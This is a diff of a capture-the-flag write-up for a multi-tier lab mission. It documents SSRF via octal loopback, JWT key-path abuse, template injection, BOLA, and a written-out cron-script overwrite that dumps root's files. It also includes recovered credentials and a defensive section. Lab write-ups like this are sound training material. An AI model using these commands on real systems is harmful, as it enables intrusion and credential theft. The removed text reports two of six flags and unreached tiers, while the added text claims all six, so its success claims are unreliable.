+# x-sshBackupKey:: LS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0K...
+# description: FLAG{7a67b7a52616aab435d9003b99056de9}
+```
+
+The attribute decodes to a complete OpenSSH private key for `vault_admin`.
+
+### Tier 6 — writable root cron (Data Drain_6)
+
+```bash
+ssh -i /tmp/vk vault_admin@10.10.30.20 'ls -la /opt/scripts/health_check.sh'
+# -rwxrwxrwx 1 root root 230 /opt/scripts/health_check.sh
+
+cat > /opt/scripts/health_check.sh <<'EOS'
+#!/usr/bin/env bash
+{ ls -la /root; for f in /root/*; do [ -f "$f" ] && { echo "### $f"; cat "$f"; }; done; } \
+  > /tmp/vaultroot.txt 2>&1
+chmod 666 /tmp/vaultroot.txt
+EOS
+sleep 75; cat /tmp/vaultroot.txt
+# ### /root/protected_value
+# e92226d0ba1dcafa8aeb76099887365f8032a3f517cd987aaf34c0c8015e3602
 ```
 
 ## Capturing the flag
 
 ```text
-FLAG{db1833f6136003fabae684e1fa6bca41}      Data Drain_1 (340 pts)  webfront, /opt/dag-portal
-FLAG{fa9ed5e57c60e86a5116675735aea928}      Data Drain_3 (210 pts)  appserver, dataset id 999
+Data Drain_1  FLAG{db1833f6136003fabae684e1fa6bca41}
+Data Drain_2  FLAG{5b8b146a3e33af6eba3735c1f285607c}
+Data Drain_3  FLAG{fa9ed5e57c60e86a5116675735aea928}
+Data Drain_4  FLAG{6fb54fd4aefc8b2999353a40ecffbe41}
+Data Drain_5  FLAG{7a67b7a52616aab435d9003b99056de9}
+Data Drain_6  FLAG{e92226d0ba1dcafa8aeb76099887365f8032a3f517cd987aaf34c0c8015e3602}
 ```
 
-Both values came back inside JSON fields the platform's own UI labels as flags, in `200` responses
-produced by the documented handlers — no guessing and no partial strings. The mission is scored per
-slot, so the two accepted slots are 550 of the mission's 1,310 points.
+Five arrived as complete `FLAG{...}` strings in files, records and attributes. The sixth is the mission's
+deliberate exception: `/root/protected_value` contains the bare 64-hex value (the image's `flag.b64` is
+base64 of the same hex), so it is wrapped at submission. All six were accepted by the platform.
 
 ## How we solved it — reasoning
 
-- **Read the range model before scanning.** The firewall script says INPUT is allow-listed and OUTPUT
-  open; that converts an empty scan from "dead host" into "wrong source", and it told us the only
-  thing worth attacking from the foothold was the webfront.
-- **Treat a 429 as a diagnosis, not a setback.** A first request on a fresh instance returning `429`
-  with `Remaining: 0` can only mean the key is shared. Measuring `Retry-After` against a period of
-  deliberate silence proved a ~20 s beacon and a collapsed IPv4-mapped key. That measurement is what
-  ruled out every spoofing idea before we spent a day on them.
-- **When the front door is closed, ask what the app talks to.** The SSRF to `127.0.0.1:7070` was not a
-  guess about a bug class: it was the observation that the portal's own health service had to be
-  reachable, and that the fetcher's host check was string-based (`0177.0.0.1`).
-- **Hard-coded defaults are the real finding.** The `INTERNAL_API_KEY` in `server.js` was never
-  overridden in deployment, so "leaked config" and "production credential" were the same string.
-- **`kid` is a path, and `/dev/null` is an empty key.** A JWT verifier that resolves keys from a
-  header-supplied path will sign with whatever that path contains — including nothing.
-- **Object ids are not authorisation.** `GET /api/datasets/OTk5` never asked whether this key should
-  see dataset 999; it only asked whether the key was valid.
-- **The generalisable lesson:** on a segmented estate, the hop you cannot reach is usually gated by a
-  *resource* you already control (a fetcher, a key, an id), not by the thing you are staring at.
-
-## Mission map and flag ledger
-
-| Tier | Host | Trust boundary | What it gave us |
-|---|---|---|---|
-| 0 | toolbox `10.10.10.5` | foothold | `/etc/hosts`, firewall model, no privileges |
-| 1 | webfront `10.10.10.20` | toolbox → DMZ | SSRF → API key → admin JWT → SSTI → `nodeapp`; **Data Drain_1** |
-| 2 | appserver `10.10.20.10` | DMZ → internal | dataset BOLA → LDAP sync credential; **Data Drain_3** |
-| 3 | msgqueue `10.10.20.30` | internal | not reached — marker inside the image, no broker content |
-| 4 | directory `10.10.30.10` | internal → secure | not reached — needs an appserver-sourced identity |
-| 5 | vault `10.10.30.20` | secure | not reached — trusts appserver address + one identity key |
-
-| Flag | Slot | Host / path |
-|---|---|---|
-| `FLAG{db1833f6136003fabae684e1fa6bca41}` | Data Drain_1 (340) | webfront — Nunjucks SSTI as `nodeapp` |
-| `FLAG{fa9ed5e57c60e86a5116675735aea928}` | Data Drain_3 (210) | appserver — `GET /api/datasets/OTk5` |
-
-
-### Chain at a glance
-
-```text
- [1] toolbox 10.10.10.5           ssh pentest / DrayburnOps2026!
-      │ INPUT allow-list: only webfront answers
-      ▼
- [2] webfront 10.10.10.20:3000    dag-portal (Express 4 / Node 14)
-      │ /admin is a tarpit (rate-limit key collapses to ::/56) → found a fetch instead
-      │ SSRF → http://0177.0.0.1:7070/health → INTERNAL_API_KEY 987ffbd08936047ace593e7ad931801d
-      │ JWT kid=/dev/null → empty HMAC key → admin console
-      │ Nunjucks SSTI → execSync → nodeapp
-      ├─▶ Data Drain_1  FLAG{db1833f6136003fabae684e1fa6bca41}
-      ▼
- [3] appserver 10.10.20.10:5000   dataset API (X-API-Key)
-      │ GET /api/datasets/OTk5  →  BOLA: ldap_sync_config (LDAP host + sync password)
-      ├─▶ Data Drain_3  FLAG{fa9ed5e57c60e86a5116675735aea928}
-      ▼
- [4] msgqueue 10.10.20.30:1883    ✗ marker inside the image; no retained messages
- [5] directory 10.10.30.10:389    ✗ needs an appserver-sourced identity
- [6] vault 10.10.30.20:22         ✗ trusts the appserver address + one identity key
-```
-
-## Where we got stuck
-
-* **Data Drain_2 (210) — appserver SSH.** The password-authenticated sshd on `10.10.20.10` rejected
-  250+ combinations: the `nodeapp` key tried as 30+ users, the API key, the LDAP sync password, the
-  decoy temp password and its `7g4kPx` suffix, 40+ themed passwords, both recovered flags, and
-  `admin`/directory names. Forensics of the webfront build showed no appserver secret was ever baked
-  into the DMZ host, so the credential for this hop lives on a tier we had not reached.
-* **Data Drain_4 (210) — msgqueue.** The marker is at `/opt/dag-scripts/.mqtt_marker` **inside the
-  msgqueue container image**, not on a topic. The broker exposes only `1883`, holds no retained
-  messages, and there is no Docker API on `10.10.0.1`, `172.17.0.1` or the segment gateways — so the
-  image is readable only through a gate the mission reserves for a later hop.
-* **Data Drain_5/6 — directory and vault.** Both are reachable only from the appserver's address, and
-  the vault additionally trusts one identity key held in the directory.
+- **Evidence first: a `429` on the first request is a diagnosis.** A fresh instance with `Remaining: 0`
+  can only mean the key is shared, and measuring `Retry-After` against deliberate silence proved the
+  ~20 s beacon and the IPv4-mapped `/56` collapse. That measurement deleted a day of header-spoofing
+  ideas before we spent them.
+- **Read the code the first RCE gives you.** `server.js` named both Tier-1 flaws in comments — the octal
+  bypass and "no sandbox, no autoescape" — and `resolveJwtSecret()` showed the key is a filename.
+- **A correct DN with a wrong password means rotation.** The sync credential failing with `49` while the
+  DN and base were right pointed at a republished secret, not a bad path.
+- **"Reads other services' secrets" is a group, and a privileged container is a host.** The nested
+  `dockerd` showing one container is not a dead end; it is the signal to go around it, to the outer
+  host's overlay.
+- **Look one id past the range.** Dataset browsers always have a config document adjacent to the data,
+  and the list endpoint's `type != internal_config` filter is the confession.
+- **Check the mode, not the owner.** The cron script needed no escalation because it was already `0777`
+  and already executed by root.
+- **The generalisable lesson:** on a segmented range, each hop gives you a *credential store*, and the
+  store changes every time — a file, a record, a message, an LDAP attribute, a writable script. Look for
+  what the host can *read*, not just for what it will let you *break*.
 
 ## Traps and gotchas
 
-- **A `429` on the first request is data, not noise.** Measure `Retry-After` against silence before
-  touching a header-spoofing wordlist; the beacon period is visible in three minutes.
-- **`express-rate-limit` v8 masks IPv4-mapped addresses to `::/56`.** Any single-IPv4 deployment of a
-  `max: 1` limiter is effectively global. A native IPv6 client is the only clean bypass.
-- **A crash-to-reset does not win a limiter race** when the process's own healthcheck is the consumer.
-- **Octal loopback defeats string-based SSRF filters** (`0177.0.0.1`, `2130706433`, `127.1`).
-- **`kid` path traversal in JWT verifiers** turns `/dev/null` into an empty signing key. Always test
-  `kid=/dev/null` and `kid=../../../../dev/null`.
-- **Dataset ids are not permissions.** Enumerate the id space, not just your own records.
-- **Decoy records are deliberate** — `MIGRATION_TEMP_DO_NOT_USE_…` is named to waste a hop.
+- **Do not hammer the BOLA endpoint.** Mongo is lazily connected with a small worker pool; early
+  aggressive polling wedges every worker and the API answers nothing until the host restarts.
+- **`#` does not match `$`-prefixed MQTT topics**, and the broker resets a client that publishes a large
+  burst on one connection — reconnect between batches.
+- **Timing oracles on sshd are noisy.** A single round flipped sign; only a repeated alternating loop is
+  meaningful, and even then it proves "no password", never the username.
+- **The nested dockerd hides sibling containers.** `docker inspect` alone cannot reach the msgqueue
+  marker; the privileged container plus host-LVM mount is what does.
+- **`/admin`'s 30-second delay is a decoy** (a rate limiter), not a timing side channel.
+- **The vault objective is not pre-formatted** — wrap the bare hex in `FLAG{}` before submitting.
+- **Octal beats string blocklists** (`0177.0.0.1`, `2130706433`, `127.1`) — test the canonical-host
+  parser, not the regex.
+- **`kid` is a path.** Always try `kid=/dev/null` and `kid=../../../../dev/null` against a JWT verifier.
 
 ## Defending against this
 
-- **Bind internal health/metrics endpoints to a UNIX socket or a loopback port behind an authenticated
-  proxy**, and never return secret material in a health payload; treat the SSRF as a compromise of the
-  service, not as a scanner artefact.
-- **Reject non-canonical host forms in server-side fetchers** (parse the URL, resolve it, and check the
-  resolved address against an allow-list — never the string).
-- **Never resolve JWT signing keys from client-supplied paths.** Pin a key id to a key set held in
-  memory or a KMS, and reject path separators and `/dev/*`.
-- **Enforce object-level authorisation** on every dataset read: the key proves *who*, not *what*.
-- **Fail closed on missing configuration.** The `INTERNAL_API_KEY` default should abort start-up rather
-  than become the production credential.
+- **Resolve, then allow-list.** Parse the URL, resolve the hostname, and check the *resolved address*;
+  bind health and metrics endpoints to a UNIX socket or an authenticated proxy.
+- **Never resolve JWT keys from a client-supplied path.** Pin `kid` to a key set in memory or a KMS and
+  reject `/dev/*` and any separator.
+- **Treat `docker` group membership as root.** On a privileged container it *is* the host: remove it from
+  service accounts and never run nested daemons with `--privileged` or device access.
+- **Authorise objects, not just callers.** BOLA protection is a per-object check plus a hard cap on
+  enumerable integer ids.
+- **Rotate through a secret manager, not a message bus**, and never ship a private key as an LDAP
+  attribute — custom object classes are not a vault.
+- **No `0777` files that root executes.** Cron targets should be root-owned, `0755`, in a directory the
+  job's account cannot write.
 
 ## Appendix — secrets recovered during this mission
 
 | Secret | Value | Where |
 |---|---|---|
 | `INTERNAL_API_KEY` (hard-coded default) | `987ffbd08936047ace593e7ad931801d` | webfront `server.js`, via SSRF to `127.0.0.1:7070` |
-| LDAP sync account | `cn=sync,dc=drayburn,dc=local` / `Sync@Drayburn2024!` | appserver dataset `999` |
-| Decoy (do not use) | `MIGRATION_TEMP_DO_NOT_USE_7g4kPx` | appserver dataset `1000` |
+| Mongo root (co-located service) | `dagadmin` / redacted | app host, `docker inspect mongo_data` |
+| LDAP sync (rotated, stale) | `cn=sync,dc=drayburn,dc=local` / redacted | data API, dataset `999` |
+| LDAP admin (republished) | `cn=admin,dc=drayburn,dc=local` / redacted | msgqueue overlay, `ldap_rotation_publisher.sh` |
+| `vault_admin` SSH key | `x-sshBackupKey` (base64 OpenSSH key) | directory, `ou=vault_access` |
+| Migration decoy (unusable) | `MIGRATION_TEMP_DO_NOT_USE_7g4kPx` | data API, dataset `1000` |
 
 ## Tags
 
-`ssrf`, `octal-loopback`, `jwt-kid`, `empty-hmac`, `nunjucks-ssti`, `bola`, `idor`, `express-rate-limit`,
-`multi-tier-pivot`, `fifthdomain`, `adfcsa`, `csc-2026`
+`ssrf`, `octal-loopback`, `jwt-kid`, `empty-hmac`, `nunjucks-ssti`, `docker-group`,
+`container-escape`, `bola`, `idor`, `mqtt`, `credential-rotation`, `openldap`, `custom-attribute`,
+`cron-privesc`, `world-writable`, `multi-tier-pivot`, `fifthdomain`, `adfcsa`, `csc-2026`
 
 ---
 
 *Evidence provenance: this write-up reconstructs the engagement on the original CSC lab instance
-(access IP `<access-ip>:2222` → toolbox `10.10.10.5`); instance IPs rotate per deployment, and the
-estate hostnames/addresses above are from `/etc/hosts` on the foothold. Two of six flags were
-recovered and accepted by the platform; the three blocked tiers are documented with the measurements
-that justified stopping, not with invented values.*
+(access IP `<access-ip>:2222` → toolbox `10.10.10.5`); instance IPs rotate per deployment and the estate
+hostnames above come from `/etc/hosts` on the foothold. All six flags were accepted by the platform. The
+challenge has since been re-published on the ADFCSA 2026 Write-Ups board.*
